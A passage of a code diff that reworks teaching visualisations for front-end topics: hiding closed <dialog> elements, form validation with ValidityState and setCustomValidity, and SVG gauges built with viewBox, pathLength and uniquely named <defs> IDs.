-                        stage: rowHTML("UA Default Rule", [{ t: "dialog:not([open]) { display: none } (User-Agent origin)", c: "is-cmp" }]),
-                        note: "Step 1: Browser User-Agent stylesheet hides closed <code>&lt;dialog&gt;</code> elements via <code>display: none</code>.",
-                    },
-                    {
-                        stage: rowHTML("Author CSS Bug", [{ t: ".confirm-dialog { display: flex } (Author origin BEATS User-Agent!)", c: "is-out" }]),
-                        note: "Step 2: Writing unscoped <code>display: flex</code> in Author CSS overrides UA <code>display: none</code>!",
-                    },
-                    {
-                        stage: rowHTML("Page Load Symptom", [{ t: "Closed <dialog> renders permanently visible inline on page load!", c: "is-out" }]),
-                        note: "Step 3: Even after calling <code>dialog.close()</code>, removing <code>[open]</code> fails to hide the dialog box!",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "ALWAYS scope layout display to dialog[open] (and [popover]:popover-open)!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never set <code>display: flex | grid</code> on bare <code>dialog</code> or <code>[popover]</code> selectors without their open-state attribute/pseudo-class.",
-                    },
+                    step(screen("The browser's own rule", trigger, "n-idle", "<dialog>: display: none", "n-idle"), [{ t: "no [open] attribute" }], "A closed <code>&lt;dialog&gt;</code> is hidden by one rule in the browser stylesheet: <code>dialog:not([open]) { display: none }</code>."),
+                    step(screen("Author CSS adds a layout", trigger, "n-idle", ".confirm-dialog { display: flex }", "n-act"), [{ t: "author rule", c: "is-act" }, { t: "no [open] in the selector", c: "is-out" }], "A developer wants a flex layout and writes <code>.confirm-dialog { display: flex }</code>. The selector does not mention <code>[open]</code>."),
+                    step(screen("The cascade compares the two rules", trigger, "n-idle", "display: flex wins over display: none", "n-cmp"), [{ t: "author origin beats browser origin", c: "is-cmp" }, { t: "specificity is not even compared" }], "Both rules match the closed dialog. An author rule always beats a browser (user-agent) rule, so <code>display</code> becomes <code>flex</code>."),
+                    step(screen("Page load", trigger, "n-idle", "closed dialog is VISIBLE", "n-out"), [{ t: "open = false", c: "is-cmp" }, { t: "display = flex", c: "is-out" }], "The page loads and the confirmation box is on the screen, although nobody opened it. It has no backdrop and the page behind it stays clickable."),
+                    step(screen("showModal()", "page: inert behind ::backdrop", "n-idle", "modal dialog in the top layer", "n-act"), [{ t: "open = true" }, { t: "looks correct", c: "is-done" }], "The user clicks <code>Delete Cluster</code> and the code calls <code>showModal()</code>. While the dialog is open it looks right, so the bug is easy to miss in a test."),
+                    step(screen("The user presses Cancel", trigger, "n-idle", "closed dialog STILL visible", "n-out"), [{ t: "open = false", c: "is-cmp" }, { t: "display = flex", c: "is-out" }], "<code>close()</code> removes <code>[open]</code> and takes the dialog out of the top layer. The author rule still matches, so the box stays on the screen."),
+                    step(screen("The broken box is not a modal", trigger, "n-idle", "buttons still reachable with Tab", "n-out"), [{ t: "no focus trap", c: "is-out" }, { t: "no backdrop", c: "is-out" }], "The leftover box is a plain part of the page. A keyboard user can Tab into its <code>Delete Cluster</code> button even though no confirmation is running."),
+                    step(screen("Fix: scope the display rule", trigger, "n-idle", ".confirm-dialog[open] { display: flex }", "n-act"), [{ t: "rule needs [open]", c: "is-done" }], "Add the open state to the selector. When <code>[open]</code> is missing, the author rule no longer matches and the browser rule <code>display: none</code> applies again."),
+                    step(screen("After the fix", trigger, "n-done", "closed: display: none", "n-idle"), [{ t: "closed = hidden", c: "is-done" }, { t: "open = flex", c: "is-done" }], "<b>Conclusion.</b> Set <code>display: flex</code> or <code>grid</code> only on <code>dialog[open]</code> and <code>[popover]:popover-open</code>, never on the bare element or class."),
                 ]);
             }
+            const trigger = "page with [Delete Cluster] button";
+            const inert = "page: inert behind ::backdrop";
             return trace([
-                {
-                    stage: rowHTML("1. Closed State", [{ t: "No [open] attr -> UA display: none hides dialog cleanly", c: "is-done" }]),
-                    note: "Step 1: Scoping <code>.confirm-dialog[open] { display: grid; }</code> leaves closed dialogs hidden at <code>0px</code>.",
-                },
-                {
-                    stage: rowHTML("2. trigger -> showModal()", [{ t: "Promotes to Top Layer + ::backdrop + traps Tab + autofocuses [Cancel]", c: "is-act" }]),
-                    note: "Step 2: <code>showModal()</code> makes the background page <code>inert</code> and focuses non-destructive <code>Cancel</code> safely.",
-                },
-                {
-                    stage: rowHTML("3. Submit value='delete'", [{ t: "<form method='dialog'> sets dialog.returnValue = 'delete' & closes!", c: "is-done" }]),
-                    note: "Step 3: Native <code>method=\"dialog\"</code> closes the modal and records the clicked button's <code>value</code> with zero JS click boilerplate.",
-                },
-                {
-                    stage: rowHTML("4. Focus Restored", [{ t: "Browser automatically restores .focus() back to #delete-trigger!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>&lt;dialog&gt;</code> + <code>.confirm-dialog[open]</code> + <code>&lt;form method=\"dialog\"&gt;</code> handles Top Layer, focus trapping, Escape, and focus restoration natively.",
-                },
+                step(screen("Closed", trigger, "n-idle", "<dialog>: display: none", "n-idle"), [{ t: "open = false" }, { t: 'returnValue = ""' }], "The dialog is in the markup but closed. The layout rule is <code>.confirm-dialog[open] { display: grid }</code>, so it does not match yet and nothing is drawn."),
+                step(screen("Click the trigger", "[Delete Cluster] has focus", "n-act", "still closed", "n-idle"), [{ t: "click #delete-trigger", c: "is-act" }, { t: "next: showModal()" }], "The user activates <code>Delete Cluster</code>. The click handler calls <code>dialog.showModal()</code>, and the browser remembers where the focus was."),
+                step(screen("Top layer", trigger, "n-idle", "dialog[open] { display: grid }", "n-act"), [{ t: "open = true", c: "is-act" }, { t: "painted above every z-index", c: "is-done" }], "<code>showModal()</code> adds <code>[open]</code> and moves the dialog to the top layer. A parent with <code>overflow: hidden</code> can no longer clip it."),
+                step(screen("Backdrop and inert page", inert, "n-cmp", "modal dialog", "n-done"), [{ t: "::backdrop dims and blurs" }, { t: "page is inert", c: "is-done" }], "A <code>::backdrop</code> covers the page. The rest of the document is <code>inert</code>: it cannot be clicked or reached with <code>Tab</code>, with no script."),
+                step(screen("Focus starts on the safe button", inert, "n-idle", "[Cancel] autofocus   [Delete Cluster]", "n-act"), [{ t: "focus: Cancel", c: "is-done" }, { t: "Enter = cancel", c: "is-done" }], "<code>autofocus</code> puts the focus on <code>Cancel</code>. A quick press of <code>Enter</code> cannot delete the cluster by accident."),
+                step(screen("The user chooses", inert, "n-idle", "submit button value=\"delete\"", "n-act"), [{ t: "form method=dialog", c: "is-act" }, { t: "no request is sent" }], "The user moves to <code>Delete Cluster</code> and presses it. It is a submit button inside <code>&lt;form method=\"dialog\"&gt;</code>, so the form closes the dialog instead of sending data."),
+                step(screen("Closed with an answer", trigger, "n-idle", "open removed, display: none", "n-done"), [{ t: 'returnValue = "delete"', c: "is-done" }, { t: "close event fires", c: "is-act" }], "The browser copies the button <code>value</code> into <code>dialog.returnValue</code>, removes <code>[open]</code> and fires <code>close</code>. The handler checks for <code>\"delete\"</code>."),
+                step(screen("Focus returns", "[Delete Cluster] has focus again", "n-done", "hidden", "n-idle"), [{ t: "page interactive again", c: "is-done" }, { t: "focus restored", c: "is-done" }], "The page is no longer inert and the browser puts the focus back on the button that had it before. A keyboard user continues from the same place."),
+                step(screen("What the platform did for you", trigger, "n-done", "no portal, no focus-trap library", "n-done"), [{ t: "top layer", c: "is-done" }, { t: "inert", c: "is-done" }, { t: "Escape", c: "is-done" }, { t: "returnValue", c: "is-done" }], "<b>Conclusion.</b> <code>showModal()</code>, <code>&lt;form method=\"dialog\"&gt;</code> and <code>.confirm-dialog[open]</code> give a safe modal: top layer, inert page, Escape, answer value and focus return."),
             ]);
         },
     };
 
     VIZ["t21-validity-lifecycle"] = {
         title: "Native Form Constraint Validation & ValidityState Lifecycle",
-        legend: [["lg-act", "checking constraint"], ["lg-out", "invalid flag true"], ["lg-done", "all flags clear -> valid"]],
+        legend: [["lg-act", "current step"], ["lg-out", "invalid flag true"], ["lg-done", "all flags clear -> valid"]],
         build() {
+            const step = (value, flags, ui, note) => ({
+                stage: stackHTML(
+                    flagRow("value", [{ t: value, c: "is-act" }]),
+                    flagRow("validity", flags.map(([t, c]) => ({ t, c }))),
+                    flagRow("on screen", ui.map(([t, c]) => ({ t, c })))
+                ),
+                note,
+            });
+            const bad = "is-out";
+            const ok = "is-done";
             return trace([
-                {
-                    stage: rowHTML("Initial Untouched Load", [{ t: "input[required] value='' -> :invalid=true, :user-invalid=FALSE (calm UI!)", c: "is-done" }]),
-                    note: "Stage 1: On page load, <code>:user-invalid</code> stays false so untouched empty fields don't shout premature red errors.",
-                },
-                {
-                    stage: panesHTML([
-                        { title: "User Types 'abc' & Blurs", items: [{ text: "minlength='8' -> validity.tooShort = true", cls: "is-out" }, { text: "validity.valid = false", cls: "is-out" }] },
-                        { title: "Visual & ARIA State", items: [{ text: ":user-invalid matches -> red border", cls: "is-act" }, { text: "aria-invalid='true' + #err-msg", cls: "is-act" }] },
-                    ]),
-                    note: "Stage 2: After dirty blur (or submit attempt), <code>tooShort</code> fails and <code>:user-invalid</code> activates inline error feedback.",
-                },
-                {
-                    stage: rowHTML("Submit While Invalid", [{ t: "form.checkValidity() === false -> preventDefault() + firstInvalid.focus()", c: "is-out" }]),
-                    note: "Stage 3: Custom submit handler blocks network POST and moves keyboard focus directly to the first invalid control.",
-                },
-                {
-                    stage: rowHTML("User Enters 'prod-eu-01'", [{ t: "tooShort=false, patternMismatch=false, customError=false -> valid=TRUE!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Native <code>ValidityState</code> + <code>:user-invalid</code> + server-side schema verification deliver accessible validation without heavy JS libraries.",
-                },
+                step('""', [["valueMissing", bad], ["valid = false", bad]], [["no red yet", ok]], "The field is <code>&lt;input required minlength=\"8\" pattern=\"[a-z0-9\\-]+\"&gt;</code>. On load it is empty, so <code>validity.valueMissing</code> is already true and <code>:invalid</code> matches."),
+                step('""', [["valueMissing", bad], ["valid = false", bad]], [[":invalid matches", "is-cmp"], [":user-invalid does not", ok]], "The page stays calm. <code>:user-invalid</code> waits until the user has worked with the field, so an untouched form shows no errors."),
+                step('"Abc"', [["valueMissing: false", ok], ["patternMismatch", bad], ["tooShort", bad]], [["still typing", "is-act"]], "The user types <code>Abc</code>. The value is no longer missing, but the capital <code>A</code> breaks the pattern and <code>3 &lt; 8</code> sets <code>tooShort</code>."),
+                step('"Abc" (field left)', [["patternMismatch", bad], ["tooShort", bad], ["valid = false", bad]], [[":user-invalid matches", bad], ["red border", bad]], "The user leaves the field. Now <code>:user-invalid</code> matches and the CSS draws the error style."),
+                step('"Abc" (submit)', [["checkValidity() = false", bad]], [["preventDefault()", "is-act"], ["focus first invalid field", "is-act"], ['aria-invalid="true" + message', bad]], "With <code>novalidate</code> the form shows no browser bubble. The submit handler sees <code>checkValidity() === false</code>, writes the message and moves focus to the field."),
+                step('"abc"', [["patternMismatch: false", ok], ["tooShort", bad]], [["message: at least 8 characters", bad]], "The user changes the value to <code>abc</code>. The pattern is satisfied now; only <code>tooShort</code> is left, so the message names that one rule."),
+                step('"prod-eu-01"', [["patternMismatch: false", ok], ["tooShort: false", ok], ["valid = true", ok]], [["red style removed", ok]], "At <code>prod-eu-01</code> (10 characters) every flag is false. <code>:user-invalid</code> stops matching and the handler removes <code>aria-invalid</code>."),
+                step('"prod-eu-01" (server: taken)', [["customError", bad], ["valid = false", bad]], [['setCustomValidity("Name is taken")', "is-act"]], "Some rules only the server knows. The script reports them with <code>setCustomValidity(\"Name is taken\")</code>, which turns <code>customError</code> on. An empty string turns it off."),
+                step('"prod-eu-02"', [['setCustomValidity("")', ok], ["valid = true", ok]], [["submit", ok], ["server checks again", "is-cmp"]], "<b>Conclusion.</b> <code>validity</code> flags drive the messages and <code>:user-invalid</code> sets the timing. Browser checks only help the user; the server must always validate again."),
             ]);
         },
     };
 
     VIZ["q21-custom-validity"] = {
         title: "Password Confirmation: Uncleared setCustomValidity Lockout vs Clean Reset",
-        legend: [["lg-out", "stuck customError=true"], ["lg-done", "clears via setCustomValidity('')"]],
+        legend: [["lg-act", "current step"], ["lg-out", "stuck customError=true"], ["lg-done", "clears via setCustomValidity('')"]],
         options: [
             { value: "clean", label: "Optimal: setCustomValidity(pw === confirm ? '' : msg)" },
             { value: "stuck", label: "Baseline Bug: Missing setCustomValidity('') Reset" },
         ],
         build(opt = "clean") {
+            const step = (pw, confirm, msg, extra, note) => ({
+                stage: stackHTML(
+                    flagRow("password", [{ t: pw }]),
+                    flagRow("confirm", [{ t: confirm, c: "is-act" }]),
+                    flagRow("custom message", [{ t: msg, c: msg === '""' ? "is-done" : "is-out" }]),
+                    flagRow("result", [extra])
+                ),
+                note,
+            });
+            const full = '"correct-horse-99"';
+            const err = '"Passwords must match."';
             if (opt === "stuck") {
                 return trace([
-                    {
-                        stage: rowHTML("1. User Types Typo", [{ t: "pw='horse-99', confirm='wrong' -> setCustomValidity('Must match')", c: "is-out" }]),
-                        note: "Step 1: Mismatch calls <code>setCustomValidity(\"Must match\")</code>, setting <code>validity.customError = true</code>.",
-                    },
-                    {
-                        stage: rowHTML("2. User Fixes Typo!", [{ t: "pw='horse-99', confirm='horse-99' -> handler has NO else branch!", c: "is-out" }]),
-                        note: "Step 2: User corrects <code>confirm</code> to match identically, but code forgot to call <code>setCustomValidity(\"\")</code>!",
-                    },
-                    {
-                        stage: rowHTML("3. User Clicks Submit", [{ t: "validity.customError STILL true -> form.checkValidity() === FALSE forever!", c: "is-out" }]),
-                        note: "Step 3: The form is permanently deadlocked — user cannot sign up even with matching passwords!",
-                    },
-                    {
-                        stage: rowHTML("rule", [{ t: "Any non-empty string fails validation; ONLY empty string '' clears customError!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Every path through a custom validator MUST explicitly call <code>setCustomValidity(\"\")</code> when valid.",
-                    },
+                    step('""', '""', '""', { t: "customError: false", c: "is-done" }, "The buggy handler calls <code>setCustomValidity(...)</code> only when the two fields differ. It has no <code>else</code> branch."),
+                    step(full, '""', '""', { t: "no error set yet" }, "The user types the password <code>correct-horse-99</code>. The confirmation field is still empty."),
+                    step(full, '"c"', err, { t: "customError: true", c: "is-out" }, "The user types the first character of the confirmation. <code>c</code> is not equal to the password, so the handler stores an error message."),
+                    step(full, '"correct-hors"', err, { t: "correct: still typing", c: "is-cmp" }, "While the user is still typing, an error is fair: the two values do differ."),
+                    step(full, full, err, { t: "values match, error stays", c: "is-out" }, "Now both values are <code>correct-horse-99</code>. The <code>if</code> is false, so no code runs and the old message is still there."),
+                    step(full, full, err, { t: "validity.valid: false", c: "is-out" }, "Any non-empty custom message keeps <code>validity.customError</code> true. The field is invalid although its value is right."),
+                    step(full, full, err, { t: "submit blocked", c: "is-out" }, "The user presses <code>Create Account</code>. The browser says \"Passwords must match.\" and sends nothing."),
+                    step('"correct-horse-99!"', '"correct-horse-99!"', err, { t: "still blocked", c: "is-out" }, "Retyping both fields does not help, because no line of code ever sets the message back to an empty string. The user can only reload the page."),
+                    step(full, full, '""', { t: "fix: else branch with \"\"", c: "is-done" }, "<b>Conclusion.</b> A custom validator must set the state on every run: <code>setCustomValidity(match ? \"\" : message)</code>. Only the empty string clears <code>customError</code>."),
                 ]);
             }
             return trace([
-                {
-                    stage: rowHTML("1. Mismatch Detected", [{ t: "confirm='wrong' -> setCustomValidity('Passwords must match.')", c: "is-act" }]),
-                    note: "Step 1: While strings differ, <code>customError</code> marks the confirmation field invalid.",
-                },
-                {
-                    stage: rowHTML("2. User Fixes Confirm", [{ t: "pw === confirm -> setCustomValidity('') called immediately on input!", c: "is-done" }]),
-                    note: "Step 2: Passing empty string <code>\"\"</code> clears <code>validity.customError</code> to <code>false</code> instantaneously.",
-                },
-                {
-                    stage: rowHTML("3. Autofill Contract", [{ t: "autocomplete='new-password' unlocks OS strong-password generator", c: "is-done" }]),
-                    note: "Step 3: Semantic <code>autocomplete=\"new-password\"</code> lets password managers generate and save credentials cleanly.",
-                },
-                {
-                    stage: rowHTML("4. Submit Succeeds", [{ t: "validity.valid === true -> account created cleanly!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Computing <code>const msg = match ? \"\" : \"...\"</code> and calling <code>setCustomValidity(msg)</code> unconditionally prevents lockout bugs.",
-                },
+                step('""', '""', '""', { t: "listen to input on both fields", c: "is-act" }, "One function computes the message and passes it to <code>setCustomValidity()</code> on every <code>input</code> event of both password fields."),
+                step(full, '""', '""', { t: "empty confirm: left to required" }, "The password is typed and confirm is empty. The message stays <code>\"\"</code>; the <code>required</code> attribute already covers an empty field."),
+                step(full, '"c"', err, { t: "customError: true", c: "is-out" }, "At the first character the values differ, so <code>customError</code> turns true."),
+                step(full, '"wrong"', err, { t: "submit would be blocked", c: "is-out" }, "A wrong confirmation such as <code>wrong</code> keeps the message. <code>aria-describedby</code> links the field to the error text <code>#pw-err</code>."),
+                step(full, full, '""', { t: "customError: false", c: "is-done" }, "The user corrects it. The same line now passes <code>\"\"</code>, so the error is cleared on that very keystroke."),
+                step('"correct-horse-99!"', full, err, { t: "error returns", c: "is-out" }, "Then the user edits the first field. Because the function also listens there, the mismatch is found at once."),
+                step(full, full, '""', { t: "valid again", c: "is-done" }, "The password is put back. The message is <code>\"\"</code> again and both fields are valid."),
+                step(full, full, '""', { t: 'autocomplete="new-password"', c: "is-done" }, "<code>autocomplete=\"new-password\"</code> on both fields lets a password manager suggest and save a strong password."),
+                step(full, full, '""', { t: "form.checkValidity(): true", c: "is-done" }, "<b>Conclusion.</b> Calculate the message and always pass it to <code>setCustomValidity()</code>, also when it is empty. Then the form can never stay locked."),
             ]);
         },
     };
 
     VIZ["t22-svg-viewbox-dash"] = {
         title: "Inline SVG Coordinate Projection: viewBox='-50 -50 100 100' & pathLength='100'",
-        legend: [["lg-act", "projecting coordinate"], ["lg-done", "normalized 0..100 stroke"]],
+        legend: [["lg-act", "current step"], ["lg-done", "normalized 0..100 stroke"]],
         build() {
+            const frame = (label, a, aState, b, bState) =>
+                layoutStageSVG(760, 140, label, [
+                    { x: 40, y: 46, w: 320, h: 56, label: a, state: aState },
+                    { x: 400, y: 46, w: 320, h: 56, label: b, state: bState },
+                ]);
+            const step = (stage, attr, note) => ({ stage: stackHTML(stage, flagRow("code", [{ t: attr, c: "is-act" }])), note });
             return trace([
-                {
-                    stage: layoutStageSVG(760, 140, "Outer CSS Viewport: 200x200px | Inner Camera: viewBox='-50 -50 100 100'", [
-                        { x: 260, y: 30, w: 240, h: 92, label: "Origin (0, 0) Dead-Center -> Projects to (100px, 100px)!", state: "n-act" },
-                    ]),
-                    note: "Step 1: Centering <code>viewBox=\"-50 -50 100 100\"</code> places <code>(0, 0)</code> at the exact middle of the <code>200×200px</code> frame (<code>2×</code> scale).",
-                },
-                {
-                    stage: rowHTML("Perimeter Normalization", [{ t: "<circle cx='0' cy='0' r='40' pathLength='100' />", c: "is-act" }]),
-                    note: "Step 2: Instead of calculating <code>2 * π * 40 = 251.33</code> in JS, the SVG attribute <code>pathLength=\"100\"</code> normalizes circumference to <code>100</code> units!",
-                },
-                {
-                    stage: rowHTML("CSS Dash Formula", [{ t: "stroke-dasharray: 100; stroke-dashoffset: calc(100 - var(--score))", c: "is-done" }]),
-                    note: "Step 3: Setting <code>--score: 82</code> computes <code>stroke-dashoffset: 18</code>, sweeping exact <code>82%</code> of the circle from 12 o'clock!",
-                },
-                {
-                    stage: rowHTML("Rotation & Theme", [{ t: "stroke='currentColor' + transform-box: fill-box; transform-origin: center", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Centered <code>viewBox</code>, <code>pathLength=\"100\"</code>, <code>currentColor</code>, and <code>transform-box: fill-box</code> power zero-JS vector gauges.",
-                },
+                step(frame("Two sizes", "page box: 200 x 200 px", "n-idle", "viewBox: 100 x 100 units", "n-act"), 'width="200" height="200" viewBox="-50 -50 100 100"', "<code>width</code> and <code>height</code> set the box on the page. <code>viewBox</code> sets the drawing units inside it: here <code>100 x 100</code>, so 1 unit is <code>2px</code>."),
+                step(frame("Where the origin lands", "unit (-50, -50) = px (0, 0)", "n-idle", "unit (0, 0) = px (100, 100)", "n-done"), '<circle cx="0" cy="0" r="40">', "The window starts at <code>-50 -50</code>, so the point <code>(0, 0)</code> is in the exact middle of the frame."),
+                step(frame("The circle on screen", "r = 40 units", "n-idle", "radius on screen = 80px", "n-done"), "screen = (unit - min) x 200 / 100", "A radius of <code>40</code> units is drawn as <code>80px</code>. A bigger <code>width</code> scales the whole drawing with no change to the shapes."),
+                step(frame("The length of the ring", "real length: 2 x pi x 40 = 251.33", "n-cmp", 'pathLength="100": count it as 100', "n-act"), '<circle r="40" pathLength="100">', "Dash values normally use the real length, <code>251.33</code> units. <code>pathLength=\"100\"</code> tells the browser to treat the whole ring as <code>100</code>."),
+                step(frame("One dash, one full turn", "dash = 100", "n-act", "visible: 100 of 100", "n-done"), "stroke-dasharray: 100", "<code>stroke-dasharray: 100</code> makes one dash as long as the whole ring, followed by an equal gap. With no offset the ring is complete."),
+                step(frame("Offset hides the dash", "offset = 100", "n-act", "visible: 0 of 100", "n-idle"), "stroke-dashoffset: 100", "An offset of <code>100</code> shifts the dash completely out of the ring, so only the gap is left."),
+                step(frame("A score of 82", "offset = 100 - 82 = 18", "n-act", "visible: 82 of 100", "n-done"), "stroke-dashoffset: calc(100 - var(--score))", "Set <code>--score: 82</code> and the offset becomes <code>18</code>. Exactly <code>82%</code> of the ring shows, and a transition can animate it without JavaScript."),
+                step(frame("Where the arc starts", "default start: 3 o'clock", "n-cmp", "rotate(-90deg): 12 o'clock", "n-done"), "transform: rotate(-90deg)", "A circle starts at 3 o'clock. A <code>-90deg</code> turn around <code>(0, 0)</code>, the circle's center, moves the start to the top."),
+                step(frame("Theme and reuse", "stroke: currentColor", "n-done", "color comes from CSS", "n-done"), 'stroke="currentColor"', "<code>currentColor</code> takes the CSS <code>color</code> of the element, so hover and dark theme work with one rule."),
+                step(frame("Result", "viewBox sets the units", "n-done", "pathLength sets the percent", "n-done"), "--score drives the gauge", "<b>Conclusion.</b> Choose a <code>viewBox</code> that makes the math easy, give the shape <code>pathLength=\"100\"</code>, and drive the dash offset with a custom property."),
             ]);
         },
     };
 
     VIZ["q22-svg-pathlength"] = {
         title: "Pure-CSS SVG Gauge Sweep & Fixing Duplicate <defs> ID Collisions",
-        legend: [["lg-out", "blank icon / mis-sized arc"], ["lg-done", "exact 82% sweep + unique defs"]],
+        legend: [["lg-act", "current step"], ["lg-out", "blank icon / mis-sized arc"], ["lg-done", "exact 82% sweep + unique defs"]],
         options: [
             { value: "clean", label: "Optimal: pathLength='100' + Unique / Non-display:none Defs" },
             { value: "bug", label: "Baseline: Guessed Dasharray + Hidden Duplicate id='a'" },
         ],
         build(opt = "clean") {
+            const two = (label, a, aState, b, bState) =>
+                layoutStageSVG(760, 140, label, [
+                    { x: 40, y: 46, w: 320, h: 56, label: a, state: aState },
+                    { x: 400, y: 46, w: 320, h: 56, label: b, state: bState },
+                ]);
+            const step = (stage, chip, c, note) => ({ stage: stackHTML(stage, flagRow("fact", [{ t: chip, c }])), note });
             if (opt === "bug") {
                 return trace([
-                    {
-                        stage: rowHTML("Bug 1: Guessed Dasharray", [{ t: "stroke-dasharray: 240 on r=40 (251.33 actual) -> gap glitch at 100%!", c: "is-out" }]),
-                        note: "Guessing pixel perimeter leaves an unintended notch or reaches 100% prematurely at 95% score.",
-                    },
-                    {
-                        stage: rowHTML("Bug 2: Hidden Drawer SVG", [{ t: "<div style='display:none'><svg><linearGradient id='a'>...</svg></div>", c: "is-out" }]),
-                        note: "A collapsed mobile drawer earlier in the DOM defines generic <code>&lt;linearGradient id=\"a\"&gt;</code> inside <code>display: none</code>.",
-                    },
-                    {
-                        stage: rowHTML("Header Icon Resolves url(#a)", [{ t: "Matches FIRST #a in document (inside display:none!) -> RENDERS BLANK!", c: "is-out" }]),
-                        note: "Because inline SVG IDs are document-global, the visible desktop header icon points to the dead hidden gradient!",
-                    },
-                    {
-                        stage: rowHTML("verdict", [{ t: "Never put shared SVG <defs> inside display:none or leave generic id='a'", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Prefix inline SVG <code>&lt;defs&gt;</code> IDs uniquely and normalize curved strokes with <code>pathLength=\"100\"</code>.",
-                    },
+                    step(two("Part 1: the gauge", "circle r = 40", "n-idle", "real length 251.33", "n-cmp"), "stroke-dasharray: 250 (a guess)", "is-act", "The gauge should show a score. The developer guesses that the ring is <code>250</code> units long. It is really <code>2 x pi x 40 = 251.33</code>."),
+                    step(two("Aim: 82%", "offset 45", "n-act", "drawn: 250 - 45 = 205", "n-cmp"), "205 / 251.33 = 81.6%", "is-cmp", "The offset <code>45</code> was tuned by hand. It draws <code>205</code> units, which is <code>81.6%</code> and not the wanted <code>82%</code>."),
+                    step(two("Score 100", "offset 0", "n-act", "drawn: 250 of 251.33", "n-out"), "gap of 1.33 units", "is-out", "Even a full score cannot close the ring: a small notch of <code>1.33</code> units stays. Change <code>r</code> and every guessed number is wrong."),
+                    step(two("Part 2: the icons", 'drawer (display: none): id="a"', "n-idle", 'header icon: id="a"', "n-idle"), "two gradients, one ID", "is-out", "Two exported SVG files both contain <code>&lt;linearGradient id=\"a\"&gt;</code>. The first copy sits inside a hidden mobile drawer."),
+                    step(two("The header asks for its paint", "first #a in the document", "n-act", 'header: fill="url(#a)"', "n-act"), "IDs are global in the page", "is-cmp", "SVG IDs share one namespace with the whole HTML page. <code>url(#a)</code> takes the first match, not the gradient in the same SVG."),
+                    step(two("Desktop: drawer visible", "gradient can be painted", "n-done", "header icon shows", "n-done"), "bug not visible yet", "is-cmp", "While the drawer is displayed, the borrowed gradient works and looks the same, so tests on a wide screen pass."),
+                    step(two("Mobile: drawer hidden", "#a is under display: none", "n-out", "header icon is BLANK", "n-out"), "paint reference fails", "is-out", "When the drawer is <code>display: none</code>, its gradient is not available. The header icon, which was never hidden, disappears."),
+                    step(two("Both bugs have one cause", "a guessed length", "n-out", "a shared generic ID", "n-out"), "fix: pathLength + unique IDs", "is-done", "<b>Conclusion.</b> Do not guess lengths: use <code>pathLength=\"100\"</code>. Do not keep generic IDs inside hidden SVG: give every <code>&lt;defs&gt;</code> ID a unique name."),
                 ]);
             }
+            const gauge = (score) => two("Gauge: --score: " + score, "offset = 100 - " + score + " = " + (100 - score), "n-act", "visible arc: " + score + "%", "n-done");
             return trace([
-                {
-                    stage: rowHTML("1. Shared 0x0 Sprite", [{ t: "<svg width='0' height='0' style='position:absolute'> (NOT display:none!)", c: "is-done" }]),
-                    note: "Step 1: Host shared gradients (<code>#tt-brand-grad</code>) in a <code>0×0</code> positioned SVG so <code>url(#tt-brand-grad)</code> always paints.",
-                },
-                {
-                    stage: cellsHTML(["--score: 0 (offset 100)", "--score: 40 (offset 60)", "--score: 82 (offset 18)", "--score: 100 (offset 0)"], { 2: "is-done" }, { 2: "82% exact!" }),
-                    note: "Step 2: <code>pathLength=\"100\"</code> maps <code>--score: 0..100</code> linearly to <code>stroke-dashoffset: 100..0</code> on any path or circle.",
-                },
-                {
-                    stage: rowHTML("3. 12-o'clock Origin", [{ t: "viewBox='-50 -50 100 100' + .gauge-arc { transform: rotate(-90deg) }", c: "is-done" }]),
-                    note: "Step 3: Rotating <code>-90deg</code> around centered <code>(0, 0)</code> starts the progress sweep cleanly at the top.",
-                },
-                {
-                    stage: rowHTML("4. Accessible Role", [{ t: "<svg role='img' aria-label='Service health score: 82%'>", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Zero JavaScript geometry calls, zero duplicate-ID blackouts, and clean screen-reader announcements.",
-                },
+                step(two("The gauge markup", 'viewBox="-50 -50 100 100"', "n-idle", 'circle r=40 pathLength="100"', "n-act"), "ring counts as 100 units", "is-done", "The circle is centred on <code>(0, 0)</code> and <code>pathLength=\"100\"</code> makes its real length of <code>251.33</code> count as <code>100</code>."),
+                step(gauge(0), "stroke-dasharray: 100", "is-act", "With <code>--score: 0</code> the offset is <code>100</code>: the single dash is shifted away and only the grey track shows."),
+                step(gauge(40), "calc(100 - var(--score))", "is-act", "At <code>--score: 40</code> the offset is <code>60</code>, so <code>40%</code> of the ring is drawn."),
+                step(gauge(82), "exact, no guessing", "is-done", "At <code>--score: 82</code> the offset is <code>18</code>. The <code>transition</code> draws the arc to exactly <code>82%</code>."),
+                step(two("Start at the top", "rotate(-90deg)", "n-act", "arc starts at 12 o'clock", "n-done"), "turns around the circle center", "is-done", "A circle begins at 3 o'clock. Rotating <code>-90deg</code> around <code>(0, 0)</code> moves the start to 12 o'clock."),
+                step(two("Name for screen readers", 'role="img"', "n-act", 'aria-label="...health score: 82%"', "n-done"), "one image with a name", "is-done", "<code>role=\"img\"</code> and <code>aria-label</code> make a screen reader announce one image with the score."),
+                step(two("Shared gradient", '<svg width="0" height="0">', "n-act", "id: tt-brand-grad", "n-done"), "NOT display: none", "is-done", "Shared <code>&lt;defs&gt;</code> live once in a <code>0 x 0</code> absolutely positioned SVG with a unique ID. It takes no space but can still paint."),
+                step(two("Hide the drawer", "drawer: display: none", "n-idle", "header icon still painted", "n-done"), "url(#tt-brand-grad) works", "is-done", "Both places use <code>&lt;use href=\"#ico-orb\"&gt;</code>. Hiding one instance has no effect on the gradient that the other one needs."),
+                step(two("Result", "exact 82% with no script", "n-done", "icons never go blank", "n-done"), "no getTotalLength()", "is-done", "<b>Conclusion.</b> <code>pathLength=\"100\"</code> turns any stroke into a percentage, and one uniquely named, non-hidden <code>&lt;defs&gt;</code> block keeps gradients working."),
             ]);
         },
     };
 
     VIZ["t23-cascade-layers"] = {
         title: "@layer Precedence Ladder & The !important Inversion Rule",
-        legend: [["lg-done", "winning declaration"], ["lg-out", "overridden layer"], ["lg-cmp", "!important inverted winner"]],
+        legend: [["lg-act", "current step"], ["lg-done", "winning declaration"], ["lg-out", "overridden"], ["lg-cmp", "!important inverted winner"]],
         options: [
